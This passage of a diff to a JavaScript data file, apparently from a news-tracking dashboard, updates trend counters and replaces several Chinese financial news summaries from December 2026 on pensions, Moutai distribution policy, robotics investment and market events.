       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       7,
        7
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21250,11 +21279,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       8,
        8
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21305,11 +21335,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       9,
        9
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21359,11 +21390,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       10,
        10
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21413,11 +21445,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       11,
        11
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21467,11 +21500,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       12,
        12
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21521,11 +21555,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       13,
        13
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21577,11 +21612,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       14,
        14
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21631,11 +21667,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       15,
        15
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21685,11 +21722,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       16,
        16
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21739,11 +21777,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       17,
        17
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21793,12 +21832,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
+       18,
        18
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -21848,12 +21888,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
+       19,
        19
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -21903,11 +21944,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       20,
        20
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -21957,12 +21999,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        4,
+       21,
        21
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -22013,12 +22056,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        5,
+       22,
        22
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -22068,12 +22112,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        6,
+       23,
        23
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -22123,13 +22168,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        7,
+       24,
        24
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -22179,13 +22225,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        8,
+       25,
        25
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -22235,15 +22282,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        4,
        6,
        9,
        15,
+       26,
        26
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22293,15 +22341,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        6,
        8,
        11,
        17,
+       27,
        27
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22351,15 +22400,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        8,
        10,
        13,
        19,
+       28,
        28
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22409,15 +22459,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        13,
        15,
        18,
        23,
+       29,
        29
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22467,15 +22518,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        14,
        16,
        19,
        24,
+       30,
        30
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22525,15 +22577,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        15,
        17,
        20,
        25,
+       31,
        31
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22583,15 +22636,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        17,
        19,
        22,
        27,
+       32,
        32
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22641,15 +22695,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        19,
        21,
        24,
        28,
+       33,
        33
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22706,9 +22761,10 @@ window.DATA = {
        28,
        31,
        32,
+       34,
        34
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22764,9 +22820,10 @@ window.DATA = {
        29,
        32,
        33,
+       35,
        35
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22822,9 +22879,10 @@ window.DATA = {
        31,
        33,
        34,
+       36,
        36
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22880,9 +22938,10 @@ window.DATA = {
        32,
        34,
        35,
+       37,
        37
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22938,9 +22997,10 @@ window.DATA = {
        33,
        35,
        36,
+       38,
        38
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -22996,9 +23056,10 @@ window.DATA = {
        34,
        36,
        37,
+       39,
        39
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -23050,16 +23111,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       39,
        41,
        21,
        36,
        36,
        38,
        39,
+       40,
        40
       ],
-      "observations": 16,
+      "observations": 17,
       "first_seen": 1796400092
      },
      "resonance": {
@@ -23117,9 +23178,10 @@ window.DATA = {
        37,
        39,
        40,
+       41,
        41
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -23177,9 +23239,10 @@ window.DATA = {
        38,
        40,
        41,
+       42,
        42
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -23203,22 +23266,22 @@ window.DATA = {
    "total": 13,
    "items": [
     {
-     "title": "一块制动踏板从设计到量产要过多少关？",
-     "url": "https://finance.eastmoney.com/news/11219,202612203959809313.html",
-     "time": "12-20 09:56",
-     "ts": 1797731802,
-     "summary": "界面新闻记者 | 周姝祺王臻武凯 尊界V800制动踏板断裂的原因已经查明。江淮汽车基于同平台方案修改制动踏板总成时，没有充分评估结构变化后的支架承载能力。 12月19日，工业和信息化部、中央网信办、市场监管总局联合调查组公布调查结论。尊界V800制动踏板总成支架断裂发生在用于连接踏板臂与支架的销轴孔处，断口符合常温下瞬时过载断裂特征。 联合调查将主要原因指向支架结构强度设计，未将驾驶者施力列为致因，也未发现制造工艺、装配质量、系统适配、环境与老化等其他潜在原因。 央视采访披露",
+     "title": "事关明年养老金，官方最新明确",
+     "url": "https://finance.eastmoney.com/news/1346,202612203959826424.html",
+     "time": "12-20 13:03",
+     "ts": 1797742982,
+     "summary": "第18届中国经济年会（2026—2027）12月20日在北京举办。中央财办分管日常工作的副主任、中央农办主任韩文秀在年会上表示，2027年，国家将适当提高城乡居民基础养老金和退休人员基本养老金，并向待遇较低的群体倾斜。 韩文秀表示，要强化普惠性、基础性、兜底性民生建设，加强政策衔接和资源统筹，提升困难群众救助帮扶质效，要织密扎牢社会保障网，适当提高城乡居民基础养老金和退休人员基本养老金，并向待遇较低的群体倾斜。 要加强“一老一小”服务体系建设，落实老年护理服务能力提升行动，开",
      "source": "东方财富股票",
      "agenda_layer": "market",
      "language": "zh",
-     "id": "c4e2bc14b5f1",
+     "id": "dba5997612d2",
      "keywords_zh": [
       "财经 / 宏观"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:c4e2bc14b5f1",
+     "topic_id": "story:dba5997612d2",
      "cluster_size": 1,
      "sources": [
       "东方财富股票"
@@ -23232,8 +23295,8 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "东方财富股票",
-       "title": "一块制动踏板从设计到量产要过多少关？",
-       "url": "https://finance.eastmoney.com/news/11219,202612203959809313.html"
+       "title": "事关明年养老金，官方最新明确",
+       "url": "https://finance.eastmoney.com/news/1346,202612203959826424.html"
       }
      ],
      "trajectory": {
@@ -23242,7 +23305,7 @@ window.DATA = {
        1
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
@@ -23257,194 +23320,26 @@ window.DATA = {
      }
     },
     {
-     "title": "一家运营12年理财平台突然停兑，警方已介入调查",
-     "url": "http://www.eeo.com.cn/2026/1220/1133022.shtml",
-     "time": "12-20 09:52",
-     "ts": 1797731530,
-     "summary": "近日，多名投资者在社交平台反映，大象国际平台出现提现问题。12月15日，大象国际发布《大象国际合伙平台转型暨业务调整通知》称，平台已平稳运行十二年，但因不可抗力因素，不得不对平台进行转型调整。大象国际称，自12月15日起停发产品、关闭充值、取款等功能，但App及网站可正常访问，客服及线下服务人员一直在线。对于资金如何返还，大象国际表示，目前正在对平台存量资金进行加紧清算，并提出“本息...",
-     "source": "经济观察网",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "4ded463e5ac1",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:4ded463e5ac1",
-     "cluster_size": 1,
-     "sources": [
-      "经济观察网"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "经济观察网",
-       "title": "一家运营12年理财平台突然停兑，警方已介入调查",
-       "url": "http://www.eeo.com.cn/2026/1220/1133022.shtml"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       2
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "铜冶炼企业倡议减产超10%！明年长协价或于史上首次转负",
-     "url": "https://finance.eastmoney.com/news/1345,202612203959809247.html",
-     "time": "12-20 09:51",
-     "ts": 1797731470,
-     "summary": "中国铜精矿加工费（TC/RCs）正在持续上涨，但是国内主流铜冶炼企业正在自发性联合减产。根据减产倡议，主要企业主动压降投料量，在设计产能基础上整体减产10%以上，市场若未回归正常则进一步加大减产幅度。 当下的金属铜市场上，美国关税备货降温，部分在美精炼铜已启运中国。市场人士预计，若回流货源陆续到港并补充国内现货供应，现货铜市场的升水或将进一步回落。加上全球对美联储进一步收紧政策的预期，铜价下行压力恐将增加。 2027年长协价或史上首次转负 根据大宗商品资讯机构——阿格斯金属报",
+     "title": "下周大事件（12月21日至12月27日）",
+     "url": "https://stock.eastmoney.com/news/11753,202612203959825991.html",
+     "time": "12-20 13:00",
+     "ts": 1797742835,
+     "summary": "新股申购/上市 下周（12月21日至12月27日）沪深北三市有2只新股申购，分别为宇隆科技、鑫巨宏。 明天（12月21日）无新股上市。限售解禁 下周（12月21日至12月27日）有48家公司限售股陆续解禁，当期解禁总市值为426.11亿元，29.97%。免责声明：本文基于AI生产，仅供参考，不构成任何投资建议，据此操作风险自担。东方财富发布此内容旨在传播更多信息，与本平台立场无关。东方财富力求但不保证数据的完全准确，如有错漏请以中国证监会指定上市公司信息披露媒体为准，东方财富",
      "source": "东方财富股票",
      "agenda_layer": "market",
      "language": "zh",
-     "id": "5b231a6062d7",
-     "keywords_zh": [
-      "美联储"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:5b231a6062d7",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "铜冶炼企业倡议减产超10%！明年长协价或于史上首次转负",
-       "url": "https://finance.eastmoney.com/news/1345,202612203959809247.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       3
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "利好来了！全球股市发出重要信号！巨额买盘年底将至",
-     "url": "https://finance.eastmoney.com/news/1352,202612203959808339.html",
-     "time": "12-20 09:50",
-     "ts": 1797731419,
-     "summary": "在经历了一轮大幅下跌和估值消化后，全球股市等来了逆向买入的信号。 近日，美国银行策略师Michael Hartnett在研究报告中表示，12月全球股市遭遇的深度抛售触发了逆向买入信号，91%的国家和地区股指低于其50日和200日移动均线，这反映出股市“严重超卖”。Hartnett指出，过去该信号触发后的四周内，股市平均涨幅通常可达至多5%。 同时，摩根大通预计，养老基金、主权财富基金等大型机构的年末调仓，可能带来约1400亿美元的全球股票买盘，较一周前的预测上调40%。 美银",
-     "source": "东方财富股票",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "307b7935e4e1",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [
-      "国投白银LOF",
-      "黄金ETF华安"
-     ],
-     "relevance_score": 3,
-     "topic_id": "story:307b7935e4e1",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "利好来了！全球股市发出重要信号！巨额买盘年底将至",
-       "url": "https://finance.eastmoney.com/news/1352,202612203959808339.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       4
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "99%的人还活在过去！硅谷大佬长文刷屏“2027 AI10倍加速！”马斯克赞同",
-     "url": "https://wallstreetcn.com/articles/3788519",
-     "time": "12-20 09:47",
-     "ts": 1797731250,
-     "summary": "一篇预测2027年AI能力将再次跃升十倍的长文，正在硅谷科技圈快速扩散。 近日，硅谷知名投资人、连续创业者Elad Gil近日发布博文《AI 10X in 2027》。他判断，AI能力在指数增长，但人类对AI的认知和应用还停留在线性速度，这道落差到2027年只会更宽。按他的估计，前沿AI实验室领先旧金山湾区其他AI公司约半年，旧金山湾区AI公司又领先其他科技公司约半年，而科技行业整体比普通大众早至少一年。金钱正在直接转化为智能，买Token就能驱动智能体完成人类团队才能完成的",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "ce8657442c16",
+     "id": "b916c24927a8",
      "keywords_zh": [
       "人工智能",
       "产品发布"
      ],
      "event_type": "产品发布",
-     "related_assets": [
-      "国投白银LOF",
-      "黄金ETF华安"
-     ],
-     "relevance_score": 5,
+     "related_assets": [],
+     "relevance_score": 0,
      "topic_id": "topic:44c0bd6213c7",
-     "cluster_size": 2,
+     "cluster_size": 3,
      "sources": [
-      "东方财富资讯",
+      "东方财富股票",
       "华尔街见闻"
      ],
      "languages": [
@@ -23455,27 +23350,32 @@ window.DATA = {
      ],
      "cluster_urls": [
       {
+       "source": "东方财富股票",
+       "title": "下周大事件（12月21日至12月27日）",
+       "url": "https://stock.eastmoney.com/news/11753,202612203959825991.html"
+      },
+      {
+       "source": "华尔街见闻",
+       "title": "风向已变！Anthropic和OpenAI下场力推，特朗普态度软化，美国AI监管“呼之欲出”",
+       "url": "https://wallstreetcn.com/articles/3788521"
+      },
+      {
        "source": "华尔街见闻",
        "title": "99%的人还活在过去！硅谷大佬长文刷屏“2027 AI10倍加速！”马斯克赞同",
        "url": "https://wallstreetcn.com/articles/3788519"
-      },
-      {
-       "source": "东方财富资讯",
-       "title": "美国家庭为AI付费占比年内翻倍！ChatGPT覆盖率超三分之二",
-       "url": "https://finance.eastmoney.com/news/1354,202612203959807848.html"
       }
      ],
      "trajectory": {
       "label": "surge",
       "points": [
-       20,
        26,
        7,
        25,
        4,
        34,
        9,
-       5
+       5,
+       2
       ],
       "observations": 24,
       "first_seen": 1785806350
@@ -23489,26 +23389,26 @@ window.DATA = {
       "agenda_layers": [
        "market"
       ],
-      "time_windows": 18
+      "time_windows": 17
      }
     },
     {
-     "title": "俄罗斯炼油厂遭袭",
-     "url": "https://finance.eastmoney.com/news/1356,202612203959808946.html",
-     "time": "12-20 09:46",
-     "ts": 1797731218,
-     "summary": "乌方称袭击俄罗斯南部一处炼油厂。 乌克兰武装部队总参谋部19日在社交媒体发文说，18日晚至19日凌晨，乌军袭击了位于俄罗斯克拉斯诺达尔边疆区的伊利斯基炼油厂。 乌军总参谋部称，过去一夜，伊利斯基炼油厂所在的谢韦尔斯基区发生多起爆炸和火灾。该炼油厂是俄南部最大的炼油厂之一，每年加工石油约660万吨，为俄罗斯军队供应燃料。 此外，过去一夜，乌军还袭击了克拉斯诺达尔边疆区滨海阿赫塔尔斯克市一处无人机港。 来源：新华社（文章来源：中国能源报）",
+     "title": "国家药监局召开医疗器械领域监管科学创新研究基地暨监管科学研究推进工作专题会议",
+     "url": "https://finance.eastmoney.com/news/11790,202612203959826222.html",
+     "time": "12-20 12:58",
+     "ts": 1797742680,
+     "summary": "近日，国家药监局医疗器械领域监管科学创新研究基地暨监管科学研究推进工作专题会议在京召开。国家药监局党组成员、副局长雷平出席并讲话。 雷平强调，要严格落实基地管理制度，加快推进基地建设，依托各基地和相关单位优势形成跨领域、跨地域、跨机构的产学研用联合体，推动监管科学研究和成果转化应用，扩大国际视野，以科技赋能监管，以监管护航创新，助推医疗器械产业高质量发展。（文章来源：人民财讯）",
      "source": "东方财富股票",
      "agenda_layer": "market",
      "language": "zh",
-     "id": "cdfa1273cc67",
+     "id": "a2d685e5c1e4",
      "keywords_zh": [
       "财经 / 宏观"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:cdfa1273cc67",
+     "topic_id": "story:a2d685e5c1e4",
      "cluster_size": 1,
      "sources": [
       "东方财富股票"
@@ -23522,8 +23422,170 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "东方财富股票",
-       "title": "俄罗斯炼油厂遭袭",
-       "url": "https://finance.eastmoney.com/news/1356,202612203959808946.html"
+       "title": "国家药监局召开医疗器械领域监管科学创新研究基地暨监管科学研究推进工作专题会议",
+       "url": "https://finance.eastmoney.com/news/11790,202612203959826222.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       3
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "茅台集团：2027年代售模式实施“赛马”机制，配套“超额累进激励”佣金制度",
+     "url": "https://finance.eastmoney.com/news/11215,202612203959826039.html",
+     "time": "12-20 12:57",
+     "ts": 1797742645,
+     "summary": "茅台六省区渠道商座谈会释放重要信号，强化代售模式成效，2027年将实施“赛马”机制。 12月19日，据贵州茅台微信公号，12月16日至18日，茅台集团党委副书记、总经理王莉在广州、郑州分别主持召开茅台酒渠道商座谈会，与来自粤豫鲁京鄂陕六地近300名渠道商代表面对面交流。会议系统解读了贵州茅台酒2027年市场政策，对渠道商关切的市场支持、考核机制、产品投放等问题作出清晰回应。 值得关注的是，对于2027年，会议透露，推动渠道商由“传统购销商”向授权“品牌运营商”转型；进一步强化",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "d00dca50e884",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:d00dca50e884",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富股票"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "茅台集团：2027年代售模式实施“赛马”机制，配套“超额累进激励”佣金制度",
+       "url": "https://finance.eastmoney.com/news/11215,202612203959826039.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       4
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "具身智能掀起“生态热” 北京人形未来五年拟投入30亿元",
+     "url": "https://finance.eastmoney.com/news/1355,202612203959824087.html",
+     "time": "12-20 12:53",
+     "ts": 1797742438,
+     "summary": "“一个人的胜利叫冠军，一群人的胜利，叫时代。”12月19日，在北京人形全球生态伙伴大会上，北京人形总经理熊友军表示：“人机共生的美好时代，无法依靠一家公司实现。”北京人形作为国地共建具身智能创新中心，在现场发布了“共生计划”，未来5年将投入30亿元用以扶持生态体系与“冠军之约”马拉松联队招募计划，将自身技术积淀与产业经验转化为全行业共享的基础设施，引领具身智能从单点技术竞争迈向生态体系共建的全新周期。 《中国经营报》记者注意到，今年以来，越来越多的具身智能企业加大生态建设的投",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "0503eb70cad5",
+     "keywords_zh": [
+      "产品发布"
+     ],
+     "event_type": "产品发布",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:0503eb70cad5",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富股票"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "具身智能掀起“生态热” 北京人形未来五年拟投入30亿元",
+       "url": "https://finance.eastmoney.com/news/1355,202612203959824087.html"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       5
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "zh"
+      ],
+      "agenda_layers": [
+       "market"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "马斯克：Grok Bot需盈亏平衡，或用户允许使用其数据训练",
+     "url": "https://finance.eastmoney.com/news/1360,202612203959826150.html",
+     "time": "12-20 12:52",
+     "ts": 1797742320,
+     "summary": "12月20日，马斯克在社交平台X上发文谈旗下Grok Bot的使用额度限制。 马斯克表示，关于Grok Bot的使用额度限制，遵循的原则是：收入至少要达到盈亏平衡，或者用户必须允许Grok使用其数据进行训练。既亏钱，又无法通过训练让Grok变得更好，显然是不可持续的。 11月初，马斯克曾表示，“提供Grok Bot的成本相对于收入来说高得不可持续。”（文章来源：经纬科创）",
+     "source": "东方财富股票",
+     "agenda_layer": "market",
+     "language": "zh",
+     "id": "d8d593f39afd",
+     "keywords_zh": [
+      "财经 / 宏观"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:d8d593f39afd",
+     "cluster_size": 1,
+     "sources": [
+      "东方财富股票"
+     ],
+     "languages": [
+      "zh"
+     ],
+     "agenda_layers": [
+      "market"
+     ],
+     "cluster_urls": [
+      {
+       "source": "东方财富股票",
+       "title": "马斯克：Grok Bot需盈亏平衡，或用户允许使用其数据训练",
+       "url": "https://finance.eastmoney.com/news/1360,202612203959826150.html"
       }
      ],
      "trajectory": {
@@ -23532,7 +23594,7 @@ window.DATA = {
        6
       ],
       "observations": 1,
-      "first_seen": 1797732695
+      "first_seen": 1797743570
      },
      "resonance": {
       "confirmed": false,
@@ -23547,130 +23609,22 @@ window.DATA = {
      }
     },
     {
-     "title": "爆炸起火，霍尔木兹海峡突发",
-     "url": "https://finance.eastmoney.com/news/11233,202612203959808868.html",
-     "time": "12-20 09:46",
-     "ts": 1797731217,
-     "summary": "伊朗革命卫队称霍尔木兹海峡又有两艘油轮爆炸起火。 伊朗伊斯兰革命卫队海军19日发表声明说，当天霍尔木兹海峡又有两艘“违规”油轮发生爆炸并起火，当天涉事油轮已达4艘。 声明说，这两艘油轮在霍尔木兹海峡东部进行船对船原油转运作业时发生爆炸。 声明还说，伊方对海上违规行为采取的应对行动“将不限于违规行为发生地点”，不受地理范围限制。 革命卫队海军当天早些时候发表声明说，两艘油轮在经霍尔木兹海峡未经许可的航线通行时触雷爆炸并起火，事发地点分别位于阿曼盖奈姆岛以北和霍尔木兹海峡东部水域",
-     "source": "东方财富股票",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "2af9f7f38bad",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:2af9f7f38bad",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "爆炸起火，霍尔木兹海峡突发",
-       "url": "https://finance.eastmoney.com/news/11233,202612203959808868.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       7
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "美邦服饰出手自救！股价首次跌破1元",
-     "url": "https://finance.eastmoney.com/news/11215,202612203959808486.html",
-     "time": "12-20 09:43",
-     "ts": 1797730980,
-     "summary": "“美特斯邦威——不走寻常路”的广告词，曾经风靡一时，该品牌也一度成为年轻群体的热门选择。如今，这家公司却滑向了退市边缘。 12月18日晚，美邦服饰(002269)公告称，公司股票当日收盘价为0.93元/股，首次低于1元，存在可能因股价低于面值被终止上市的风险。 就在公司收盘价跌破1元的当日，美邦服饰还专门发布了一份关于2027战略调整及市场关切的补充说明。 美邦服饰称，会坦然面对短期阵痛；公司明确会正视资金压力，全力改善经营基本面。公司说，组织调整的本质是缩短链路，用效率换价",
-     "source": "东方财富股票",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "631e9788faa9",
-     "keywords_zh": [
-      "产品发布"
-     ],
-     "event_type": "产品发布",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:631e9788faa9",
-     "cluster_size": 1,
-     "sources": [
-      "东方财富股票"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "东方财富股票",
-       "title": "美邦服饰出手自救！股价首次跌破1元",
-       "url": "https://finance.eastmoney.com/news/11215,202612203959808486.html"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       8
-      ],
